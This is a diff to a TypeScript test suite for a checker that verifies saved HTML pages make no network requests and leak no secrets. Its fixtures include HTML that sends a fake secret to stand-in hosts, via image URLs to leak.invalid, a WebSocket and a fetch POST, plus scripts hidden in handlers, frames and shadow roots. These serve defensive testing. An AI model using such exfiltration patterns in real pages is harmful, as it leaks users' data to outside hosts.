@@ -17,17 +17,20 @@ import {
   checkOffline,
   watchPage,
 } from '../src/open-offline.ts'
+import { frame, loadPlantedFaults, POSITIONS, shell } from '../src/planted.ts'
 import type { Finding } from '../src/scan.ts'
 import { startSinkhole } from '../src/sinkhole.ts'
 
 const BROWSER_TEST = { timeout: 120_000 }
 const POLICY = `<meta http-equiv="content-security-policy" content="default-src 'none'; img-src data:; media-src data:; font-src data:; style-src 'unsafe-inline' data:; frame-src 'self' data:; base-uri 'none'; form-action 'none'">`
 
-const page = (body: string, head = POLICY) =>
-  `<!doctype html><html><head><meta charset="utf-8">${head}</head><body>${body}</body></html>`
-const attributeValue = (text: string) => text.replaceAll('&', '&amp;').replaceAll('"', '&quot;')
+const page = (body: string, head = POLICY) => shell(body, head)
 const framed = (body: string, head = POLICY, outerHead = POLICY) =>
-  page(`<iframe sandbox="" srcdoc="${attributeValue(page(body, head))}"></iframe>`, outerHead)
+  page(frame(page(body, head)), outerHead)
+
+// Not a real credential: tests plant it and expect the check to find it.
+const SECRET = 'FAKE-SECRET-not-a-password'
+const SECRETS = [SECRET]
 
 const saved = (name: string) => fileURLToPath(new URL(`../files/${name}`, import.meta.url))
 
@@ -47,6 +50,16 @@ async function write(html: string): Promise<string> {
 
 const check = async (html: string, options?: CheckOptions): Promise<Finding[]> =>
   checkOffline(await write(html), options)
+
+const BROWSER_SIGNALS: Record<BrowserSignal, true> = {
+  sinkhole: true,
+  'browser request': true,
+  'browser script': true,
+  'browser page': true,
+  'content security policy': true,
+}
+const fromBrowser = (found: Finding[]) => found.filter(({ where }) => where in BROWSER_SIGNALS)
+const fromScan = (found: Finding[]) => found.filter(({ where }) => !(where in BROWSER_SIGNALS))
 
 function assertFound(found: Finding[], where: BrowserSignal, detail: string): void {
   assert.ok(
@@ -100,7 +113,7 @@ peer.createOffer().then((offer) => peer.setLocalDescription(offer))
 )
 
 test('a correct file with ordinary links passes', BROWSER_TEST, async () => {
-  assert.deepEqual(await checkOffline(saved('correct/page.html')), [])
+  assert.deepEqual(await checkOffline(saved('correct/page.html'), { secrets: SECRETS }), [])
 })
 
 for (const [position, pageWith] of Object.entries({ 'at the top': page, 'in a frame': framed })) {
@@ -145,16 +158,6 @@ test('a reference placed before the policy tag in a frame fails', BROWSER_TEST, 
 test('a file beside the saved one fails', BROWSER_TEST, async () => {
   const found = await check(page('<img src="sibling.png">', ''))
   assertFound(found, 'browser request', 'sibling.png')
-})
-
-// A dns-prefetch hint gives no signal here, and whether Chrome looks the name up is not known. A
-// refresh in a sandboxed frame gives none either. The static scan reports both. A failure here means
-// the browser run now sees more.
-test('a dns-prefetch hint and a refresh in a frame are not observed', BROWSER_TEST, async () => {
-  const hint = '<link rel="dns-prefetch" href="//lookup.invalid">'
-  const refresh = '<meta http-equiv="refresh" content="0;url=http://inner.invalid/">'
-  assert.deepEqual(await check(page(hint)), [])
-  assert.deepEqual(await check(framed(refresh)), [])
 })
 
 interface RunningProcess {
@@ -338,7 +341,8 @@ function standInBrowser(
     send<Result>(method: string) {
       const isAnswered = react(method, (event) => emit(event))
       if (!isAnswered) return new Promise<Result>(() => {})
-      return Promise.resolve({ targetId: 'target', sessionId: 'page', loaderId: 'load' } as Result)
+      const answer = { targetId: 'target', sessionId: 'page', loaderId: 'load' }
+      return Promise.resolve({ ...answer, documents: [], strings: [] } as Result)
     },
   }
 }
@@ -445,14 +449,6 @@ test(
   },
 )
 
-test('a delayed refresh and a lazy image far below are not observed', BROWSER_TEST, async () => {
-  const refresh = '<meta http-equiv="refresh" content="5;url=http://later.invalid/">'
-  assert.deepEqual(await check(page('', `${refresh}${POLICY}`)), [])
-  const lazy =
-    '<div style="height: 100000px"></div><img loading="lazy" src="http://lazy.invalid/a">'
-  assert.deepEqual(await check(page(lazy, '')), [])
-})
-
 test('a failure to clean up does not hide why the run failed', BROWSER_TEST, async () => {
   const tempRoot = await mkdtemp(join(tmpdir(), 'pm-'))
   const chromeOptions = { proxyPort: 1, timeLimitMs: 20_000, tempRoot }
@@ -468,3 +464,165 @@ test('a failure to clean up does not hide why the run failed', BROWSER_TEST, asy
     await rm(tempRoot, { recursive: true, force: true })
   }
 })
+
+// What the browser run shows nothing of, so only the static scan fails it. A failure here means the
+// browser run now sees more.
+const REFRESH = '<meta http-equiv="refresh" content="0;url=http://inner.invalid/">'
+const shadow = (content: string) =>
+  `<div><template shadowrootmode="open">${content}</template></div>`
+const UNSEEN_BY_BROWSER = {
+  'a dns-prefetch hint': page('<link rel="dns-prefetch" href="//lookup.invalid">'),
+  'a refresh in a sandboxed frame': framed(REFRESH),
+  'a refresh in a shadow template': page(shadow(REFRESH)),
+  'a srcset candidate that is not picked': page(
+    '<img srcset="data:image/gif;base64,R0lGODlhAQABAAAAACw= 1x, http://other.invalid/b.png 3x">',
+    '',
+  ),
+  'a manifest after the policy tag': page('<link rel="manifest" href="http://app.invalid/m">'),
+  'an icon without a policy': page('<link rel="icon" href="http://icon.invalid/i.png">', ''),
+  'a font in a shadow template': page(
+    shadow(
+      '<style>@font-face{font-family:f;src:url(http://font.invalid/f)}p{font-family:f}</style><p>x</p>',
+    ),
+    '',
+  ),
+  'a sibling file framed in a sandboxed frame': framed(
+    '<iframe src="sibling.html"></iframe>',
+    '',
+    '',
+  ),
+  'a form target and a link ping, never clicked': page(
+    '<form action="http://form.invalid/"><button>go</button></form><a href="#a" ping="http://ping.invalid/">x</a>',
+    '',
+  ),
+  'a delayed refresh': page('', `${REFRESH.replace('0;', '5;')}${POLICY}`),
+  'a lazy image far below': page(
+    '<div style="height: 100000px"></div><img loading="lazy" src="http://lazy.invalid/a">',
+    '',
+  ),
+}
+
+for (const [what, html] of Object.entries(UNSEEN_BY_BROWSER)) {
+  test(`only the static scan fails ${what}`, BROWSER_TEST, async () => {
+    const found = await check(html)
+    assert.deepEqual(fromBrowser(found), [])
+    assert.ok(fromScan(found).some(({ kind }) => kind === 'load'))
+  })
+}
+
+const SCRIPT_PLACES = {
+  'in a script element': '<script>1</script>',
+  'in an event handler': '<img src="data:," onerror="1">',
+  'in a javascript: frame address': '<iframe src="javascript:1"></iframe>',
+  'in a frame without a sandbox': '<iframe srcdoc="<script>1</script>"></iframe>',
+  'in a data: SVG object':
+    '<object data="data:image/svg+xml,<svg xmlns=%27http://www.w3.org/2000/svg%27><script>1</script></svg>"></object>',
+  'in a handler under a select element':
+    '<select><div><img src="data:," onerror="1"></div></select>',
+  'in a handler in a closed shadow root':
+    '<div><template shadowrootmode="closed"><img src="data:," onerror="1"></template></div>',
+  'that does not parse': '<script>(</script>',
+  'that stops for a debugger': '<script>debugger</script>',
+  "that takes the address of Chrome's error page":
+    '<script>1\n//# sourceURL=chrome-error://x</script>',
+}
+
+for (const [place, html] of Object.entries(SCRIPT_PLACES)) {
+  test(`a script ${place} fails the browser run`, BROWSER_TEST, async () => {
+    assertFound(await check(page(html, '')), 'browser script', 'a script from')
+  })
+}
+
+const ranScripts = (found: Finding[]) => found.filter(({ where }) => where === 'browser script')
+
+test('a script that does not run is left to the policy and the scan', BROWSER_TEST, async () => {
+  const handler = '<script>1</script><img src="data:," onerror="1">'
+  for (const html of [
+    page(handler),
+    framed(handler, '', ''),
+    page('<a href="javascript:1">x</a>', ''),
+  ]) {
+    const found = await check(html)
+    assert.deepEqual(ranScripts(found), [])
+    assert.ok(fromScan(found).some(({ kind }) => kind === 'script'))
+  }
+})
+
+test("the scripts of Chrome's own error page are not the file's", BROWSER_TEST, async () => {
+  const found = await check(page('', REFRESH))
+  assertFound(found, 'sinkhole', 'inner.invalid:80')
+  assert.deepEqual(ranScripts(found), [])
+})
+
+const searched = (html: string) => check(html, { secrets: SECRETS })
+const CLOSED_ROOT = (content: string) =>
+  `<div><template shadowrootmode="closed">${content}</template></div>`
+// None of these writes the secret where the static scan can read it whole.
+const SHOWN_SECRETS = {
+  'in content that CSS puts together':
+    '<style>p{--a:"FAKE-SECRET"}p::before{content:var(--a) "-not-a-password"}</style><p></p>',
+  'in text that a script puts together':
+    "<p></p><script>document.querySelector('p').append('FAKE-SECRET', '-not-a-password')</script>",
+  'in the value a script gives an input':
+    "<input><script>document.querySelector('input').value = ['FAKE-SECRET', 'not-a-password'].join('-')</script>",
+  'in a closed shadow root': CLOSED_ROOT(
+    '<style>p::before{content:"FAKE-SECRET" var(--b)}p{--b:"-not-a-password"}</style><p></p>',
+  ),
+  'in a frame': `<iframe sandbox="" srcdoc="<style>p{--a:'FAKE-SECRET'}p::before{content:var(--a) '-not-a-password'}</style><p></p>"></iframe>`,
+}
+
+for (const [place, html] of Object.entries(SHOWN_SECRETS)) {
+  test(`the browser run finds a secret ${place}`, BROWSER_TEST, async () => {
+    const found = await searched(page(html, ''))
+    assert.deepEqual(
+      fromScan(found).filter(({ kind }) => kind === 'secret'),
+      [],
+    )
+    assertFound(found, 'browser page', 'secret 1')
+  })
+}
+
+const ENCODED = SECRET.replaceAll('-', '%252D')
+const REQUESTED_SECRETS = {
+  'percent-encoded in an image address': `<img src="http://leak.invalid/?t=${ENCODED}">`,
+  'in the fragment of an address': `<img src="http://leak.invalid/#${SECRET}">`,
+  'in the address of a socket': `<script>new WebSocket('ws://socket.invalid/?t=' + ['FAKE', 'SECRET', 'not', 'a', 'password'].join('-'))</script>`,
+  'in the body of a request':
+    "<script>fetch('http://post.invalid/', { method: 'POST', body: ['FAKE-SECRET', 'not-a-password'].join('-') })</script>",
+}
+
+for (const [place, html] of Object.entries(REQUESTED_SECRETS)) {
+  test(`the browser run finds a requested secret ${place}`, BROWSER_TEST, async () => {
+    assertFound(await searched(page(html, '')), 'browser request', 'secret 1')
+  })
+}
+
+test('an empty secret is refused', BROWSER_TEST, async () => {
+  await assert.rejects(check(page(''), { secrets: [''] }), /empty secret/)
+})
+
+test('every faulty file fails when it is opened', BROWSER_TEST, async () => {
+  const names = (await readdir(saved('faulty'))).filter((name) => name.endsWith('.html'))
+  assert.ok(names.length > 0)
+  for (const name of names) {
+    const found = await checkOffline(saved(`faulty/${name}`))
+    assert.ok(
+      found.some(({ kind }) => kind === name.split('.')[0]),
+      name,
+    )
+  }
+})
+
+for (const { name, kind, detail, html } of await loadPlantedFaults()) {
+  test(`a planted fault fails when it is opened: ${name}`, BROWSER_TEST, async () => {
+    await Promise.all(
+      Object.entries(POSITIONS).map(async ([position, plant]) => {
+        const found = await searched(plant(html))
+        assert.ok(
+          found.some((finding) => finding.kind === kind && finding.detail.includes(detail)),
+          `${position}: no ${kind} finding about "${detail}" in ${JSON.stringify(found)}`,
+        )
+      }),
+    )
+  })
+}
